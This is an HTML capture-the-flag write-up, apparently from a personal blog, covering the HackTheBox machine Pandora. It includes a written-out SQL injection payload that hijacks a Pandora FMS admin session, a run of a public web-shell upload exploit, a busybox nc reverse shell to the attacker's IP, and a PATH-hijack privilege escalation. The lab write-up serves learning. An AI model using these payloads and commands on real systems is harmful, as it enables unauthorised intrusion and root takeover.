@@ -1,0 +1,485 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/pandora.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Pandora - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Pandora</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Pandora</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">snmp public community, process arguments leak credentials</span>
+                    <span class="tag">ssh local port forward to internal pandora fms</span>
+                    <span class="tag">pandora fms chart_generator.php pre-auth sqli session takeover (cve-2021-32099)</span>
+                    <span class="tag">pandora fms admin file upload rce (cve-2020-5844)</span>
+                    <span class="tag">mpm-itk seccomp restricted shell</span>
+                    <span class="tag">suid pandora_backup relative tar path hijack</span>
+                </div>
+
+                <img src="../../images/hackthebox/pandora/index.png" alt="Pandora Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>The TCP scan only shows SSH on 22 and Apache on 80.</p>
+
+                <pre><code>[pandora] cat nmap
+# Nmap 7.98 scan initiated Tue Dec  1 11:13:31 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.109.189
+Nmap scan report for 10.129.109.189
+Host is up (0.17s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   3072 24:c2:95:a5:c3:0b:3f:f3:17:3c:68:d7:af:2b:53:38 (RSA)
+|   256 b1:41:77:99:46:9a:6c:5d:d2:98:2f:c0:32:9a:ce:03 (ECDSA)
+|_  256 e7:36:43:3b:a9:47:8a:19:01:58:b2:bc:89:f6:51:08 (ED25519)
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+| http-methods:
+|_  Supported Methods: HEAD GET POST OPTIONS
+|_http-favicon: Unknown favicon MD5: 115E49F9A03BB97DEB840A3FE185434C
+|_http-title: Play | Landing
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Tue Dec  1 11:14:17 2026 -- 1 IP address (1 host up) scanned in 46.18 seconds</code></pre>
+
+                <p>The landing page leaks the domain in its contact emails, so <strong>panda.htb</strong> goes into <code>/etc/hosts</code>.</p>
+
+                <pre><code>[pandora] curl -i '10.129.109.189' | grep '.htb'
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+100  33560 100  33560   0      0  64527      0                              0
+                    &lt;p&gt;support@panda.htb&lt;/p&gt;
+                    &lt;p&gt;contact@panda.htb&lt;/p&gt;</code></pre>
+
+                <p>The site itself is a static template. Under <code>/assets/</code> there is even a <code>/assets/scss/_login.scss</code>, but no login page anywhere. Directory, file and vhost fuzzing all came back empty, so the web side was a dead end from the outside.</p>
+
+                <h3>SNMP</h3>
+
+                <p>When TCP gives nothing, UDP is the next place to look. A UDP scan shows <strong>SNMP on 161</strong>:</p>
+
+                <pre><code>[pandora] cat nmap_udp
+# Nmap 7.98 scan initiated Tue Dec  1 11:40:47 2026 as: nmap -Pn -v -T5 --min-rate 2000 -sU -oN nmap_udp panda.htb
+Nmap scan report for panda.htb (10.129.109.189)
+Host is up (0.16s latency).
+Not shown: 992 open|filtered udp ports (no-response)
+PORT      STATE  SERVICE
+161/udp   open   snmp
+9370/udp  closed unknown
+9877/udp  closed unknown
+18985/udp closed unknown
+21524/udp closed unknown
+21566/udp closed unknown
+28547/udp closed unknown
+31195/udp closed unknown
+
+Read data files from: /usr/bin/../share/nmap
+# Nmap done at Tue Dec  1 11:40:48 2026 -- 1 IP address (1 host up) scanned in 1.88 seconds</code></pre>
+
+                <p>SNMP v1/v2c authenticates with a plain "community string", and a lot of devices ship with <code>public</code> as the read-only one. Brute forcing communities with <code>onesixtyone</code> confirms that <code>public</code> is the only valid string:</p>
+
+                <pre><code>[pandora] onesixtyone -c /usr/share/wordlists/SecLists/Discovery/SNMP/snmp-onesixtyone.txt 10.129.109.189
+Scanning 1 hosts, 3218 communities
+10.129.109.189 [public] Linux pandora 5.4.0-91-generic #102-Ubuntu SMP Fri Nov 5 16:31:28 UTC 2021 x86_64
+10.129.109.189 [public] Linux pandora 5.4.0-91-generic #102-Ubuntu SMP Fri Nov 5 16:31:28 UTC 2021 x86_64
+[pandora] onesixtyone -c /usr/share/wordlists/SecLists/Discovery/SNMP/common-snmp-community-strings.txt 10.129.109.189
+Scanning 1 hosts, 120 communities
+10.129.109.189 [public] Linux pandora 5.4.0-91-generic #102-Ubuntu SMP Fri Nov 5 16:31:28 UTC 2021 x86_64
+10.129.109.189 [public] Linux pandora 5.4.0-91-generic #102-Ubuntu SMP Fri Nov 5 16:31:28 UTC 2021 x86_64</code></pre>
+
+                <p>Read access through <code>public</code> is enough to walk the whole MIB, including the <strong>HOST-RESOURCES</strong> process table. The <code>hrSWRunParameters</code> branch (<code>1.3.6.1.2.1.25.4.2.1.5</code>) holds the command line arguments of every running process, so any credential passed on a command line is readable by anyone who knows the community string. I dumped the tree with <code>snmpwalk</code> into a file and the process table had exactly that:</p>
+
+                <pre><code>iso.3.6.1.2.1.25.4.2.1.5.958 = STRING: "-LOw -u Debian-snmp -g Debian-snmp -I -smux mteTrigger mteTriggerConf -f -p /run/snmpd.pid"
+iso.3.6.1.2.1.25.4.2.1.5.962 = STRING: "-c sleep 30; /bin/bash -c '/usr/bin/host_check -u daniel -p HotelBabylon23'"
+iso.3.6.1.2.1.25.4.2.1.5.970 = ""
+iso.3.6.1.2.1.25.4.2.1.5.986 = STRING: "-o -p -- \\u --noclear tty1 linux"
+iso.3.6.1.2.1.25.4.2.1.5.1041 = ""
+iso.3.6.1.2.1.25.4.2.1.5.1043 = STRING: "-k start"
+iso.3.6.1.2.1.25.4.2.1.5.1131 = STRING: "-u daniel -p HotelBabylon23"</code></pre>
+
+                <p>The credentials <code>daniel:HotelBabylon23</code> work over SSH:</p>
+
+                <pre><code>[pandora] ssh daniel@panda.htb
+The authenticity of host 'panda.htb (10.129.109.189)' can't be established.
+ED25519 key fingerprint is: SHA256:yDtxiXxKzUipXy+nLREcsfpv/fRomqveZjm6PXq9+BY
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added 'panda.htb' (ED25519) to the list of known hosts.
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+daniel@panda.htb's password:
+Welcome to Ubuntu 20.04.3 LTS (GNU/Linux 5.4.0-91-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Tue  1 Dec 14:47:27 UTC 2026
+
+  System load:           0.0
+  Usage of /:            64.8% of 4.87GB
+  Memory usage:          9%
+  Swap usage:            0%
+  Processes:             232
+  Users logged in:       0
+  IPv4 address for eth0: 10.129.109.189
+  IPv6 address for eth0: dead:beef::a0de:adff:fe59:4fa1
+
+  =&gt; /boot is using 91.8% of 219MB
+
+
+0 updates can be applied immediately.
+
+
+The list of available updates is more than a week old.
+To check for new updates run: sudo apt update
+
+
+The programs included with the Ubuntu system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Ubuntu comes with ABSOLUTELY NO WARRANTY, to the extent permitted by
+applicable law.
+
+daniel@pandora:~$ id
+uid=1001(daniel) gid=1001(daniel) groups=1001(daniel)
+
+daniel@pandora:~$ ls -la
+total 28
+drwxr-xr-x 4 daniel daniel 4096 Dec  1 14:47 .
+drwxr-xr-x 4 root   root   4096 Dec  7  2021 ..
+lrwxrwxrwx 1 daniel daniel    9 Jun 11  2021 .bash_history -&gt; /dev/null
+-rw-r--r-- 1 daniel daniel  220 Feb 25  2020 .bash_logout
+-rw-r--r-- 1 daniel daniel 3771 Feb 25  2020 .bashrc
+drwx------ 2 daniel daniel 4096 Dec  1 14:47 .cache
+-rw-r--r-- 1 daniel daniel  807 Feb 25  2020 .profile
+drwx------ 2 daniel daniel 4096 Dec  7  2021 .ssh
+daniel@pandora:~$ cat /etc/passwd | grep bash
+root:x:0:0:root:/root:/bin/bash
+matt:x:1000:1000:matt:/home/matt:/bin/bash
+daniel:x:1001:1001::/home/daniel:/bin/bash</code></pre>
+
+                <p><code>daniel</code> has no flag, and the only other real user is <code>matt</code>, so the path is daniel to matt to root.</p>
+
+                <h2>Pandora FMS</h2>
+
+                <h3>What host_check talks to</h3>
+
+                <p>The process that leaked the password is a root cron job that runs <code>/usr/bin/host_check</code>. Running it by hand, it says it checks "PandoraFMS registered hosts" and writes a <code>~/.host_check</code> file:</p>
+
+                <pre><code>daniel@pandora:~$ /usr/bin/host_check -u daniel -p HotelBabylon23
+PandoraFMS host check utility
+Now attempting to check PandoraFMS registered hosts.
+
+daniel@pandora:~$ cat .host_check
+1;localhost.localdomain;192.168.1.42;Created by localhost.localdomain;Linux;;09fbaa6fdf35afd44f8266676e4872f299c1d3cbb9846fbe944772d913fcfc69;3
+2;localhost.localdomain;;Pandora FMS Server version 7.0NG.742_FIX_PERL2020;Linux;;localhost.localdomain;3</code></pre>
+
+                <p>The strings in the binary show what it actually does: a single <code>curl</code> to the Pandora FMS API on localhost, with daniel's credentials in the query string.</p>
+
+                <pre><code>daniel@pandora:~$ cat /usr/bin/host_check | xxd
+00002000: 0100 0200 0000 0000 5061 6e64 6f72 6146  ........PandoraF
+00002010: 4d53 2068 6f73 7420 6368 6563 6b20 7574  MS host check ut
+00002020: 696c 6974 7900 0000 4e6f 7720 6174 7465  ility...Now atte
+00002030: 6d70 7469 6e67 2074 6f20 6368 6563 6b20  mpting to check
+00002040: 5061 6e64 6f72 6146 4d53 2072 6567 6973  PandoraFMS regis
+00002050: 7465 7265 6420 686f 7374 732e 0000 0000  tered hosts.....
+00002060: 4669 6c65 7320 7769 6c6c 2062 6520 7361  Files will be sa
+00002070: 7665 6420 746f 207e 2f2e 686f 7374 5f63  ved to ~/.host_c
+00002080: 6865 636b 0000 0000 2f75 7372 2f62 696e  heck..../usr/bin
+00002090: 2f63 7572 6c20 2768 7474 703a 2f2f 3132  /curl 'http://12
+000020a0: 372e 302e 302e 312f 7061 6e64 6f72 615f  7.0.0.1/pandora_
+000020b0: 636f 6e73 6f6c 652f 696e 636c 7564 652f  console/include/
+000020c0: 6170 692e 7068 703f 6f70 3d67 6574 266f  api.php?op=get&amp;o
+000020d0: 7032 3d61 6c6c 5f61 6765 6e74 7326 7265  p2=all_agents&amp;re
+000020e0: 7475 726e 5f74 7970 653d 6373 7626 6f74  turn_type=csv&amp;ot
+000020f0: 6865 725f 6d6f 6465 3d75 726c 5f65 6e63  her_mode=url_enc
+00002100: 6f64 655f 7365 7061 7261 746f 725f 2537  ode_separator_%7
+00002110: 4326 7573 6572 3d64 616e 6965 6c26 7061  C&amp;user=daniel&amp;pa
+00002120: 7373 3d48 6f74 656c 4261 6279 6c6f 6e32  ss=HotelBabylon2
+00002130: 3327 203e 207e 2f2e 686f 7374 5f63 6865  3' &gt; ~/.host_che
+00002140: 636b 2032 3e2f 6465 762f 6e75 6c6c 0000  ck 2&gt;/dev/null..
+00002150: 486f 7374 2063 6865 636b 2075 6e73 7563  Host check unsuc
+00002160: 6365 7373 6675 6c21 0a50 6c65 6173 6520  cessful!.Please
+00002170: 6368 6563 6b20 796f 7572 2063 7265 6465  check your crede
+00002180: 6e74 6961 6c73 2e0a 5465 726d 696e 6174  ntials..Terminat
+00002190: 696e 6720 7072 6f67 7261 6d21 0000 0000  ing program!....
+000021a0: 486f 7374 2063 6865 636b 2073 7563 6365  Host check succe
+000021b0: 7373 6675 6c21 0a54 6572 6d69 6e61 7469  ssful!.Terminati
+000021c0: 6e67 2070 726f 6772 616d 2100 0000 0000  ng program!.....
+000021d0: 5573 7361 6765 3a20 2e2f 686f 7374 5f63  Ussage: ./host_c
+000021e0: 6865 636b 202d 7520 7573 6572 6e61 6d65  heck -u username
+000021f0: 202d 7020 7061 7373 776f 7264 2e00 5477   -p password..Tw
+00002200: 6f20 6172 6775 6d65 6e74 7320 6578 7065  o arguments expe
+00002210: 6374 6564 2e00 0000 011b 033b 3c00 0000  cted.......;&lt;...</code></pre>
+
+                <p><strong>Pandora FMS</strong> is an open source monitoring platform (in the same family as Nagios or Zabbix). Agents installed on hosts report metrics to a Pandora server, and the <strong>console</strong> is a PHP web application where operators see dashboards, manage agents and users, and which also exposes an HTTP API at <code>include/api.php</code>. On this box the console is only served on the internal vhost, which explains why nothing showed up when fuzzing <code>panda.htb</code>. A <code>curl</code> to <code>http://127.0.0.1/pandora_console/</code> from daniel's shell returns the Pandora FMS login page, with the version string <code>v7.0NG.742_FIX_PERL2020</code> in its footer.</p>
+
+                <p>To use it from my browser and Burp, I forward a local port to the box's loopback over SSH:</p>
+
+                <pre><code>[pandora] ssh -L 8081:127.0.0.1:80 daniel@panda.htb
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+daniel@panda.htb's password:
+Welcome to Ubuntu 20.04.3 LTS (GNU/Linux 5.4.0-91-generic x86_64)</code></pre>
+
+                <p>The version is <strong>v7.0NG.742_FIX_PERL2020</strong>. daniel's credentials are only good for the API, the web console refuses them for interactive login.</p>
+
+                <h3>Why CVE-2020-5844 alone is not enough</h3>
+
+                <p>The first CVE that comes up for this version is <strong>CVE-2020-5844</strong>: an authenticated remote code execution in Pandora FMS 7.0NG.742. Administrators can upload files to the server through the console (the files repository extension and the File Manager in the setup menu), and there is no check on the extension or on the target directory. Uploading a <code>.php</code> file into a directory under the web root, such as <code>pandora_console/images/</code>, means Apache will execute it when requested. I used the <a href="https://github.com/UNICORDev/exploit-CVE-2020-5844">UNICORD exploit</a>, which logs in, posts a one-line <code>system($_GET['cmd'])</code> shell through the File Manager into <code>/var/www/pandora/pandora_console/images</code> and prints the URL.</p>
+
+                <p>The catch is that it needs an <strong>administrator</strong> login, and daniel is an API-only account. So I needed a second bug to become admin first.</p>
+
+                <h3>CVE-2021-32099: pre-auth SQLi to an admin session</h3>
+
+                <p><strong>CVE-2021-32099</strong> (described in detail in <a href="https://www.sonarsource.com/blog/pandora-fms-742-critical-code-vulnerabilities-explained/">SonarSource's write-up</a>) is an unauthenticated SQL injection in <code>include/chart_generator.php</code>. That script is meant to be reachable without logging in, and it authenticates the request by building a user object from the <code>session_id</code> parameter. Internally that becomes a query on the PHP sessions table, <code>tsessions_php</code>, roughly <code>SELECT * FROM tsessions_php WHERE id_session = '&lt;session_id&gt;'</code>, with the parameter concatenated without escaping. If a row comes back, its <code>data</code> column is treated as serialized PHP session data and loaded into the current session.</p>
+
+                <p>That makes it more than a data leak. With a <code>UNION SELECT</code> I can make the query return a fake row whose <code>data</code> column is a session I write myself. <code>tsessions_php</code> has three columns (<code>id_session</code>, <code>last_active</code>, <code>data</code>), and Pandora stores the logged in user as <code>id_usuario</code>, so the payload is:</p>
+
+                <pre><code>session_id=a' UNION SELECT 'a',1,'id_usuario|s:5:"admin";' as data FROM tsessions_php WHERE '1'='1</code></pre>
+
+                <p><code>id_usuario|s:5:"admin";</code> is PHP's session serialization format for <code>$_SESSION['id_usuario'] = "admin"</code>. Because the code loads that data into <strong>my</strong> session (the one tied to my <code>PHPSESSID</code> cookie), my cookie is now logged in as <code>admin</code>. The URL encoded request, sent through the tunnel:</p>
+
+                <pre><code>http://localhost:8081/pandora_console/include/chart_generator.php?session_id=a%27%20UNION%20SELECT%20%27a%27,1,%27id_usuario|s:5:%22admin%22;%27%20as%20data%20FROM%20tsessions_php%20WHERE%20%271%27=%271</code></pre>
+
+                <img src="../../images/hackthebox/pandora/burp_request.png" alt="Burp request to chart_generator.php with the UNION payload in session_id" style="max-width: 100%; margin: 20px 0;">
+
+                <p>The response is just an empty Pandora FMS graph page, but the side effect is what matters. Loading <code>/pandora_console/</code> with the same cookie drops me straight into the dashboard as admin:</p>
+
+                <img src="../../images/hackthebox/pandora/pre_auth_sqli.png" alt="Pandora FMS console dashboard logged in as admin" style="max-width: 100%; margin: 20px 0;">
+
+                <h3>Admin password change and RCE as matt</h3>
+
+                <p>The UNICORD exploit logs in with a username and password, not with a cookie, so with the hijacked admin session I opened the admin user's profile (<code>operation/users/user_edit</code>) and set the password to <code>admin</code>. The profile form does not ask for the current password, only the CSRF token that is already on the page.</p>
+
+                <img src="../../images/hackthebox/pandora/change_password_admin.png" alt="Burp request changing the admin password through user_edit" style="max-width: 100%; margin: 20px 0;">
+
+                <p>Now CVE-2020-5844 runs through the tunnel with <code>admin:admin</code>:</p>
+
+                <pre><code>[pandora] python3 exploit-CVE-2020-5844.py -t 127.0.0.1 8081 -u admin admin
+
+        _ __,~~~/_        __  ___  _______________  ___  ___
+    ,~~`( )_( )-\|       / / / / |/ /  _/ ___/ __ \/ _ \/ _ \
+        |/|  `--.       / /_/ /    // // /__/ /_/ / , _/ // /
+_V__v___!_!__!_____V____\____/_/|_/___/\___/\____/_/|_/____/....
+
+UNICORD: Exploit for CVE-2020-5844 (Pandora FMS v7.0NG.742) - Remote Code Execution
+OPTIONS: Web Shell Mode
+USERNAME: admin
+PASSWORD: admin
+WEBFILE: unicord.php
+WEBSITE: http://127.0.0.1:8081/pandora_console
+PHPSESS: qctcad8jq160e969uiasjv2h0p
+EXPLOIT: Connected to website! Status Code: 200
+EXPLOIT: Logged into Pandora FMS!
+EXPLOIT: Web shell uploaded!
+SUCCESS: Web shell available at: http://127.0.0.1:8081/pandora_console/images/unicord.php?cmd=whoami
+
+[pandora] curl 'http://127.0.0.1:8081/pandora_console/images/unicord.php?cmd=id'
+uid=1000(matt) gid=1000(matt) groups=1000(matt)</code></pre>
+
+                <p>The web shell runs as <code>matt</code>, not <code>www-data</code>. A <code>busybox nc</code> callback turns it into a reverse shell:</p>
+
+                <pre><code>[pandora] curl 'http://127.0.0.1:8081/pandora_console/images/unicord.php?cmd=busybox%20nc%2010.10.14.241%2035337%20-e%20sh'
+n%
+[pandora] nc -lnvp 35337
+Listening on 0.0.0.0 35337
+Connection received on 10.129.109.189 39312
+id
+uid=1000(matt) gid=1000(matt) groups=1000(matt)</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>SUID pandora_backup and a relative tar</h3>
+
+                <p>Looking for SUID binaries, one is clearly custom:</p>
+
+                <pre><code>matt@pandora:/var/www/pandora/pandora_console$ find / -perm /4000 2&gt;/dev/null
+/usr/bin/pandora_backup
+
+matt@pandora:/var/www/pandora/pandora_console$ /usr/bin/pandora_backup
+PandoraFMS Backup Utility
+Now attempting to backup PandoraFMS client
+tar: /root/.backup/pandora-backup.tar.gz: Cannot open: Permission denied
+tar: Error is not recoverable: exiting now
+Backup failed!
+Check your permissions!</code></pre>
+
+                <p>The strings show the command it passes to the shell:</p>
+
+                <pre><code>cat /usr/bin/pandora_backup | xxd
+00002000: 0100 0200 0000 0000 5061 6e64 6f72 6146  ........PandoraF
+00002010: 4d53 2042 6163 6b75 7020 5574 696c 6974  MS Backup Utilit
+00002020: 7900 0000 0000 0000 4e6f 7720 6174 7465  y.......Now atte
+00002030: 6d70 7469 6e67 2074 6f20 6261 636b 7570  mpting to backup
+00002040: 2050 616e 646f 7261 464d 5320 636c 6965   PandoraFMS clie
+00002050: 6e74 0000 0000 0000 7461 7220 2d63 7666  nt......tar -cvf
+00002060: 202f 726f 6f74 2f2e 6261 636b 7570 2f70   /root/.backup/p
+00002070: 616e 646f 7261 2d62 6163 6b75 702e 7461  andora-backup.ta
+00002080: 722e 677a 202f 7661 722f 7777 772f 7061  r.gz /var/www/pa
+00002090: 6e64 6f72 612f 7061 6e64 6f72 615f 636f  ndora/pandora_co
+000020a0: 6e73 6f6c 652f 2a00 4261 636b 7570 2066  nsole/*.Backup f
+000020b0: 6169 6c65 6421 0a43 6865 636b 2079 6f75  ailed!.Check you
+000020c0: 7220 7065 726d 6973 7369 6f6e 7321 0042  r permissions!.B
+000020d0: 6163 6b75 7020 7375 6363 6573 7366 756c  ackup successful
+000020e0: 2100 5465 726d 696e 6174 696e 6720 7072  !.Terminating pr
+000020f0: 6f67 7261 6d21 0000 011b 033b 3c00 0000  ogram!.....;&lt;...</code></pre>
+
+                <p><code>tar</code> is called by name, not by its absolute path <code>/usr/bin/tar</code>. The shell started by <code>system()</code> resolves bare command names through <code>$PATH</code>, and a SUID binary inherits the caller's environment, so if I put a directory I control first in <code>PATH</code>, my own <code>tar</code> runs with the binary's privileges. That is a textbook <strong>PATH hijack</strong>.</p>
+
+                <h3>The first attempt fails: an mpm-itk restricted shell</h3>
+
+                <p>From the reverse shell, the hijack fired but did not give root. <code>chmod</code> on <code>/bin/bash</code> was denied, and a fake <code>tar</code> that just spawned <code>sh</code> came back as <code>matt</code>:</p>
+
+                <pre><code>matt@pandora:/tmp$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1183448 Jun 18  2020 /bin/bash
+matt@pandora:/tmp$ echo 'chmod u+s /bin/bash' &gt; /tmp/tar
+matt@pandora:/tmp$ chmod +x /tmp/tar
+matt@pandora:/tmp$ export PATH=/tmp:$PATH
+matt@pandora:/tmp$ /usr/bin/pandora_backup
+PandoraFMS Backup Utility
+Now attempting to backup PandoraFMS client
+chmod: changing permissions of '/bin/bash': Operation not permitted
+Backup failed!
+Check your permissions!
+matt@pandora:/tmp$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1183448 Jun 18  2020 /bin/bash
+matt@pandora:/tmp$ echo 'chmod u+s /bin/bash;' &gt; /tmp/tar
+matt@pandora:/tmp$ /usr/bin/pandora_backup
+PandoraFMS Backup Utility
+Now attempting to backup PandoraFMS client
+chmod: changing permissions of '/bin/bash': Operation not permitted
+Backup failed!
+Check your permissions!
+matt@pandora:/tmp$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1183448 Jun 18  2020 /bin/bash
+matt@pandora:/tmp$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1183448 Jun 18  2020 /bin/bash
+matt@pandora:/tmp$ echo 'sh' &gt; /tmp/tar
+matt@pandora:/tmp$ /usr/bin/pandora_backup
+PandoraFMS Backup Utility
+Now attempting to backup PandoraFMS client
+$ id
+uid=1000(matt) gid=1000(matt) groups=1000(matt)
+$</code></pre>
+
+                <p>The reason is where that shell came from. Restrictions applied to a Linux process are inherited by its children across <code>fork()</code> and <code>execve()</code> and cannot be removed. My shell descended from Apache, and this Apache runs <strong>mpm-itk</strong>, a module that runs each vhost as a different user (<code>AssignUserID</code>). That is why the Pandora PHP code runs as <code>matt</code> and not <code>www-data</code>. To stop a web process from becoming root again, mpm-itk locks the process down before handing it to PHP, with a seccomp filter that limits <code>setuid</code>/<code>setgid</code> calls to an allowed ID range (<code>LimitUIDRange</code>/<code>LimitGIDRange</code>), and depending on the configuration it also sets <code>no_new_privs</code>. The shell's status confirms a seccomp filter is active:</p>
+
+                <pre><code>matt@pandora:/home/matt/.ssh$ grep -E 'NoNewPrivs|Seccomp' /proc/self/status
+NoNewPrivs:	0
+Seccomp:	2
+```</code></pre>
+
+                <p><code>NoNewPrivs: 0</code> means the SUID bit still applied, so <code>pandora_backup</code> started with euid 0. But seccomp blocked its <code>setreuid(0,0)</code> call, so the real UID stayed <code>matt</code>. When <code>system()</code> started <code>/bin/sh</code>, the shell saw real and effective UIDs that did not match and dropped the root privileges, which is why my fake <code>tar</code> ran as <code>matt</code>. If either <code>NoNewPrivs</code> is <code>1</code> or <code>Seccomp</code> is <code>2</code>, the shell is restricted and it is worth getting a fresh login as the same user (SSH, <code>su</code>, cron) instead.</p>
+
+                <h3>matt to root over SSH</h3>
+
+                <p>From the web shell I added my public key to <code>/home/matt/.ssh/authorized_keys</code> and logged in over SSH, which gives a clean session with no inherited seccomp filter (matt's home also holds the user flag):</p>
+
+                <pre><code>[pandora] ssh matt@panda.htb
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+Welcome to Ubuntu 20.04.3 LTS (GNU/Linux 5.4.0-91-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Tue  1 Dec 16:12:42 UTC 2026
+
+  System load:           0.0
+  Usage of /:            64.9% of 4.87GB
+  Memory usage:          16%
+  Swap usage:            0%
+  Processes:             248
+  Users logged in:       1
+  IPv4 address for eth0: 10.129.109.189
+  IPv6 address for eth0: dead:beef::a0de:adff:fe59:4fa1
+
+  =&gt; /boot is using 91.8% of 219MB
+
+
+0 updates can be applied immediately.
+
+
+The list of available updates is more than a week old.
+To check for new updates run: sudo apt update
+Ubuntu comes with ABSOLUTELY NO WARRANTY, to the extent permitted by
+applicable law.
+
+Failed to connect to https://changelogs.ubuntu.com/meta-release-lts. Check your Internet connection or proxy settings
+
+
+Last login: Tue Dec  1 16:10:15 2026 from 10.10.14.241
+matt@pandora:~$</code></pre>
+
+                <p>The same hijack now works as intended:</p>
+
+                <pre><code>matt@pandora:~$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1183448 Jun 18  2020 /bin/bash
+matt@pandora:~$ echo 'chmod u+s /bin/bash' &gt; /tmp/tar
+matt@pandora:~$ chmod +x /tmp/tar
+matt@pandora:~$ export PATH=/tmp:$PATH
+matt@pandora:~$ /usr/bin/pandora_backup
+PandoraFMS Backup Utility
+Now attempting to backup PandoraFMS client
+Backup successful!
+Terminating program!
+matt@pandora:~$ ls -la /bin/bash
+-rwsr-xr-x 1 root root 1183448 Jun 18  2020 /bin/bash</code></pre>
+
+                <p>With the SUID bit set, <code>bash -p</code> keeps the root euid and reads <code>/root/root.txt</code>.</p>
+
+                <pre><code>matt@pandora:~$ bash -p
+bash-5.0# id
+uid=1000(matt) gid=1000(matt) euid=0(root) groups=1000(matt)</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Pandora</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
